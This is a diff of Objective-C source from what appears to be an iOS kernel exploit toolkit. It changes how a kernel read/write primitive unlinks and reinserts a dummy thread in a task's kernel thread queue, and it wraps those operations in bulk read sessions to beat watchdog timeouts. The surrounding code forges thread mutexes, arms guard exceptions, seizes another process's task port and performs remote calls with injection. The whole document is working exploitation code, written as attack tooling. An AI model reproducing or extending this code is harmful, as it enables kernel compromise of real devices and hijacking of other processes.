@@ -6655,26 +6655,27 @@ static BOOL RCDuoTRODummyReinsertVerify(uint64_t listHead,
                                         krw_log_block_t logger) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t v = 0;
-    if (krw_kreadbuf(listHead, &v, sizeof(v)) != KRWStatusOK ||
+    if (!RCRead64(listHead, &v, NULL, @"dummy reinsert verify head") ||
         !RCDuoTROSameNode(RCPointerForAccess(v), dummyThread)) {
         RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=verify-head");
         return NO;
     }
-    if (krw_kreadbuf(dummyThread + o->thread_task_threads + 8, &v,
-                     sizeof(v)) != KRWStatusOK ||
+    if (!RCRead64(dummyThread + o->thread_task_threads + 8, &v, NULL,
+                  @"dummy reinsert verify prev") ||
         !RCDuoTROSameNode(RCPointerForAccess(v), listHead)) {
         RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=verify-prev");
         return NO;
     }
-    if (krw_kreadbuf(dummyThread + o->thread_task_threads, &v,
-                     sizeof(v)) != KRWStatusOK ||
+    if (!RCRead64(dummyThread + o->thread_task_threads, &v, NULL,
+                  @"dummy reinsert verify next") ||
         !RCDuoTROSameNode(RCPointerForAccess(v),
                           empty ? listHead : first)) {
         RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=verify-next");
         return NO;
     }
     if (empty) {
-        if (krw_kreadbuf(listHead + 8, &v, sizeof(v)) != KRWStatusOK ||
+        if (!RCRead64(listHead + 8, &v, NULL,
+                      @"dummy reinsert verify empty") ||
             !RCDuoTROSameNode(RCPointerForAccess(v), dummyThread)) {
             RCLog(logger,
                   @"RC DUO TRO dummy-reinsert failed=1 step=verify-empty");
@@ -6682,8 +6683,8 @@ static BOOL RCDuoTRODummyReinsertVerify(uint64_t listHead,
         }
         return YES;
     }
-    if (krw_kreadbuf(first + o->thread_task_threads + 8, &v,
-                     sizeof(v)) != KRWStatusOK ||
+    if (!RCRead64(first + o->thread_task_threads + 8, &v, NULL,
+                  @"dummy reinsert verify back") ||
         !RCDuoTROSameNode(RCPointerForAccess(v), dummyThread)) {
         RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=verify-back");
         return NO;
@@ -6691,20 +6692,31 @@ static BOOL RCDuoTRODummyReinsertVerify(uint64_t listHead,
     return YES;
 }
 
-/* v7.5: put the dummy back at the head of selfTask's thread queue with
- * direct krw calls (the worker script is between phase 8 and the Restore
- * command here; a worker RPC would abort it, and the old neighbours may be
- * freed+re-tagged).  Validates the live head and its back-link first.
- * v7.6: retry with a fresh head snapshot and verify the link readback. */
+/* v7.5: put the dummy back at the head of selfTask's thread queue.
+ * Validates the live head and its back-link first.
+ * v7.6: retry with a fresh head snapshot and verify the link readback.
+ * v7.7: the whole reinsert runs inside one bulk read session through the
+ * normal RCRead64/RCWrite64 path: a direct ANE qword read without a bulk
+ * session costs tens of seconds (dozens of model loads), and the v7.6
+ * verification reads pushed the AST-armed window past both the worker's
+ * 120 s Restore wait and SpringBoard's 120 s watchdog check-in. */
 static BOOL RCDuoTRODummyReinsert(uint64_t selfTask, uint64_t dummyThread,
                                   krw_log_block_t logger) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t listHead = selfTask + o->task_threads;
     if (!dummyThread || !listHead) return NO;
-    for (unsigned attempt = 1; attempt <= 3; ++attempt) {
+    BOOL openedSession = NO;
+    NSError *sessionError = nil;
+    if (RCReadSessionBegin(&sessionError, @"dummy reinsert")) {
+        openedSession = YES;
+    } else {
+        RCLog(logger, @"RC DUO TRO dummy-reinsert session=0 error=%@",
+              sessionError.localizedDescription ?: @"unknown");
+    }
+    BOOL reinserted = NO;
+    for (unsigned attempt = 1; attempt <= 3 && !reinserted; ++attempt) {
         uint64_t rawFirst = 0, back = 0, first = 0;
-        if (krw_kreadbuf(listHead, &rawFirst, sizeof(rawFirst)) !=
-            KRWStatusOK) {
+        if (!RCRead64(listHead, &rawFirst, NULL, @"dummy reinsert head")) {
             RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=head");
             continue;
         }
@@ -6720,8 +6732,8 @@ static BOOL RCDuoTRODummyReinsert(uint64_t selfTask, uint64_t dummyThread,
              * to itself. */
             uint64_t rawNext = 0;
             uint64_t next = 0;
-            if (krw_kreadbuf(dummyThread + o->thread_task_threads, &rawNext,
-                             sizeof(rawNext)) == KRWStatusOK) {
+            if (RCRead64(dummyThread + o->thread_task_threads, &rawNext, NULL,
+                         @"dummy reinsert next")) {
                 next = RCPointerForAccess(rawNext);
                 BOOL emptyNow = RCDuoTROSameNode(next, listHead);
                 if (RCIsKernelPointer(next) && !RCDuoTROSameNode(next, dummyThread) &&
@@ -6731,19 +6743,22 @@ static BOOL RCDuoTRODummyReinsert(uint64_t selfTask, uint64_t dummyThread,
                     RCLog(logger,
                         @"RC DUO TRO dummy-reinsert at=head first=0x%016llx head=0x%016llx already=1",
                         emptyNow ? listHead : next, listHead);
-                    return YES;
+                    reinserted = YES;
+                    break;
                 }
             }
             continue;
         }
         if (RCDuoTROSameNode(first, listHead)) {
             /* empty queue: the dummy becomes the only member */
-            if (krw_kwrite64_exact(dummyThread + o->thread_task_threads,
-                                   listHead) != KRWStatusOK ||
-                krw_kwrite64_exact(dummyThread + o->thread_task_threads + 8,
-                                   listHead) != KRWStatusOK ||
-                krw_kwrite64_exact(listHead, dummyThread) != KRWStatusOK ||
-                krw_kwrite64_exact(listHead + 8, dummyThread) != KRWStatusOK) {
+            if (!RCWrite64(dummyThread + o->thread_task_threads, listHead,
+                           NULL, @"dummy reinsert empty next") ||
+                !RCWrite64(dummyThread + o->thread_task_threads + 8, listHead,
+                           NULL, @"dummy reinsert empty prev") ||
+                !RCWrite64(listHead, dummyThread, NULL,
+                           @"dummy reinsert empty head-next") ||
+                !RCWrite64(listHead + 8, dummyThread, NULL,
+                           @"dummy reinsert empty head-prev")) {
                 RCLog(logger,
                       @"RC DUO TRO dummy-reinsert failed=1 step=empty");
                 continue;
@@ -6751,10 +6766,11 @@ static BOOL RCDuoTRODummyReinsert(uint64_t selfTask, uint64_t dummyThread,
             if (!RCDuoTRODummyReinsertVerify(listHead, dummyThread, 0, YES,
                                              logger)) continue;
             RCLog(logger, @"RC DUO TRO dummy-reinsert at=head empty=1");
-            return YES;
+            reinserted = YES;
+            break;
         }
-        if (krw_kreadbuf(first + o->thread_task_threads + 8, &back,
-                         sizeof(back)) != KRWStatusOK) {
+        if (!RCRead64(first + o->thread_task_threads + 8, &back, NULL,
+                      @"dummy reinsert first-prev")) {
             RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=first");
             continue;
         }
@@ -6763,13 +6779,14 @@ static BOOL RCDuoTRODummyReinsert(uint64_t selfTask, uint64_t dummyThread,
                   back);
             continue;
         }
-        if (krw_kwrite64_exact(dummyThread + o->thread_task_threads,
-                               first) != KRWStatusOK ||
-            krw_kwrite64_exact(dummyThread + o->thread_task_threads + 8,
-                               listHead) != KRWStatusOK ||
-            krw_kwrite64_exact(first + o->thread_task_threads + 8,
-                               dummyThread) != KRWStatusOK ||
-            krw_kwrite64_exact(listHead, dummyThread) != KRWStatusOK) {
+        if (!RCWrite64(dummyThread + o->thread_task_threads, first, NULL,
+                       @"dummy reinsert next") ||
+            !RCWrite64(dummyThread + o->thread_task_threads + 8, listHead,
+                       NULL, @"dummy reinsert prev") ||
+            !RCWrite64(first + o->thread_task_threads + 8, dummyThread, NULL,
+                       @"dummy reinsert first-prev") ||
+            !RCWrite64(listHead, dummyThread, NULL,
+                       @"dummy reinsert head-next")) {
             RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1 step=write");
             continue;
         }
@@ -6778,9 +6795,18 @@ static BOOL RCDuoTRODummyReinsert(uint64_t selfTask, uint64_t dummyThread,
         RCLog(logger,
             @"RC DUO TRO dummy-reinsert at=head first=0x%016llx head=0x%016llx",
             first, listHead);
-        return YES;
+        reinserted = YES;
+        break;
     }
-    return NO;
+    if (openedSession) {
+        NSError *endError = nil;
+        if (!RCReadSessionEnd(&endError, @"dummy reinsert")) {
+            RCLog(logger,
+                  @"RC DUO TRO dummy-reinsert session_end=0 error=%@",
+                  endError.localizedDescription ?: @"unknown");
+        }
+    }
+    return reinserted;
 }
 
 /*
@@ -6799,6 +6825,7 @@ static BOOL RCSetExceptionPortWithTRODance(
     BOOL *actionsMayBeInstalled, BOOL *dummyMutexSafe,
     BOOL *helperReleased,
     BOOL *dummyReinsertFailed,
+    BOOL *dummyLeftUnlinked,
     krw_log_block_t logger, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     pthread_t helperPthread = NULL;
@@ -6820,6 +6847,7 @@ static BOOL RCSetExceptionPortWithTRODance(
     if (dummyMutexSafe) *dummyMutexSafe = YES;
     if (helperReleased) *helperReleased = NO;
     if (dummyReinsertFailed) *dummyReinsertFailed = NO;
+    if (dummyLeftUnlinked) *dummyLeftUnlinked = NO;
 
     void *setPorts = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
     if (!setPorts) {
@@ -6979,7 +7007,18 @@ static BOOL RCSetExceptionPortWithTRODance(
      * store, so PerfPowerServices' thread walk cannot lock the forged
      * thread_mutex (and hold the ANE lock the worker needs).
      * v7.6: retry a failed validation; if the unlink still cannot be proven,
-     * abort before the mutex forge instead of running the old exposed dance. */
+     * abort before the mutex forge instead of running the old exposed dance.
+     * v7.7: do the unlink link reads/writes inside one bulk read session;
+     * without a session a direct ANE qword read costs tens of seconds. */
+    {
+        NSError *unlinkSessionError = nil;
+        if (RCReadSessionBegin(&unlinkSessionError, @"TRO dummy unlink")) {
+            readSessionOpen = YES;
+        } else {
+            RCLog(logger, @"RC DUO TRO dummy-unlink session=0 error=%@",
+                  unlinkSessionError.localizedDescription ?: @"unknown");
+        }
+    }
     {
         BOOL unlinked = NO;
         for (unsigned attempt = 1; attempt <= 3 && !unlinked; ++attempt) {
@@ -6994,6 +7033,16 @@ static BOOL RCSetExceptionPortWithTRODance(
             goto cleanup;
         }
         troDummyHidden = YES;
+    }
+    if (readSessionOpen) {
+        NSError *unlinkEndError = nil;
+        if (!RCReadSessionEnd(&unlinkEndError, @"TRO dummy unlink")) {
+            RCLog(logger, @"RC DUO TRO dummy-unlink session_end=0 error=%@",
+                  unlinkEndError.localizedDescription ?: @"unknown");
+            if (error && !*error) *error = unlinkEndError;
+            goto cleanup;
+        }
+        readSessionOpen = NO;
     }
     // Once the owner field may have changed, no Mach operation may target the
     // dummy until the ownerless handoff has been proved by readback. The
@@ -7355,20 +7404,30 @@ cleanup:
      * v7.6: pthread_join the exited helper first, so its own pthread_exit has
      * finished unlinking from the queue before we splice the dummy into it;
      * a failed reinsert is reported to the caller (no thread_terminate on an
-     * unlinked thread). */
-    if (troDummyHidden && (success || !helperResumed)) {
+     * unlinked thread).
+     * v7.7: the reinsert reads are slow without a bulk read session, and this
+     * cleanup still runs inside the AST-armed window (the guard exception has
+     * been raised; the worker is waiting for the Restore command).  When the
+     * caller can defer it (dummyLeftUnlinked), leave the dummy unlinked and
+     * let the session end reinsert it; the probes still reinsert right here. */
+    if (troDummyHidden) {
         BOOL helperReallyGone = !helperResumed || !helperPthread ||
             atomic_load_explicit(&gRCDuoHelperExited, memory_order_acquire);
         if (helperResumed && helperPthread && helperReallyGone) {
             (void)pthread_join(helperPthread, NULL);
         }
-        if (!RCDuoTRODummyReinsert(selfTask, dummyThread, logger)) {
-            if (dummyReinsertFailed) *dummyReinsertFailed = YES;
-            RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1");
+        if (dummyLeftUnlinked) {
+            *dummyLeftUnlinked = YES;
+        } else if (success || !helperResumed) {
+            if (!RCDuoTRODummyReinsert(selfTask, dummyThread, logger)) {
+                if (dummyReinsertFailed) *dummyReinsertFailed = YES;
+                RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1");
+            }
+            troDummyHidden = NO;
+        } else {
+            RCLog(logger, @"RC DUO TRO dummy-reinsert skipped=1");
+            troDummyHidden = NO;
         }
-        troDummyHidden = NO;
-    } else if (troDummyHidden) {
-        RCLog(logger, @"RC DUO TRO dummy-reinsert skipped=1");
     }
     if (helperResumed) {
         usleep(20000);
@@ -7513,7 +7572,7 @@ BOOL krw_duo_owned_helper_probe(RCDuoWorkerIO *io,
         targetCtid, dummyMach, dummyThread, dummyTro, masks, exceptionPort,
         EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64, NULL,
         NULL, &actionsMayBeInstalled, &dummyMutexSafe, &helperReleased, NULL,
-        logger, &operationError);
+        NULL, logger, &operationError);
     if (handoffPassed && dummyMutexSafe) {
         exception_mask_t returnedMasks[EXC_TYPES_COUNT] = {0};
         exception_handler_t handlers[EXC_TYPES_COUNT] = {0};
@@ -7950,7 +8009,7 @@ static BOOL RCAcquireTargetTaskPort(
             EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES,
             ARM_THREAD_STATE64, &postWake, NULL,
             &actionsMayBeInstalled, &dummyMutexSafe, &helperReleased, NULL,
-            logger, &operationError)) goto cleanup;
+            NULL, logger, &operationError)) goto cleanup;
     actionsMayBeInstalled = YES;
     RCLog(logger,
         @"RC DUO TASK_PORT exception_action=installed behavior=DEFAULT ast=issued");
@@ -10956,6 +11015,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     BOOL actionsMayBeInstalled = NO;
     BOOL dummyMutexSafe = YES;
     BOOL dummyReinsertFailed = NO;
+    BOOL dummyUnlinked = NO;
     BOOL guardPatched = NO, guardFieldsPatched = NO;
     BOOL injectionPatched = NO;
     BOOL readSessionOpen = NO, replyReadSessionOpen = NO;
@@ -11414,7 +11474,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
                 EXCEPTION_STATE | MACH_EXCEPTION_CODES,
                 ARM_THREAD_STATE64, &postWake, &guardArm,
                 &actionsMayBeInstalled, &dummyMutexSafe, NULL,
-                &dummyReinsertFailed, logger, &operationError)) goto cleanup;
+                &dummyReinsertFailed, &dummyUnlinked,
+                logger, &operationError)) goto cleanup;
         actionsMayBeInstalled = YES;
         // The worker arms the guard fields and issues AST_GUARD only after the
         // exception action is live; the validated exception message is the
@@ -11886,6 +11947,16 @@ cleanup:
     }
     if (MACH_PORT_VALID(selfThreadMach)) {
         mach_port_deallocate(mach_task_self(), selfThreadMach);
+    }
+    /* v7.7: put the dummy back now that the target has been replied to and
+     * the AST-armed window is over.  Runs inside its own bulk read session
+     * so the link reads/writes take seconds, not tens of seconds. */
+    if (dummyUnlinked) {
+        if (!RCDuoTRODummyReinsert(selfTask, dummyThread, logger)) {
+            dummyReinsertFailed = YES;
+            RCLog(logger, @"RC DUO TRO dummy-reinsert failed=1");
+        }
+        dummyUnlinked = NO;
     }
     if (MACH_PORT_VALID(dummyThreadMach)) {
         if (dummyMutexSafe && helperReleaseSafe && !dummyReinsertFailed) {
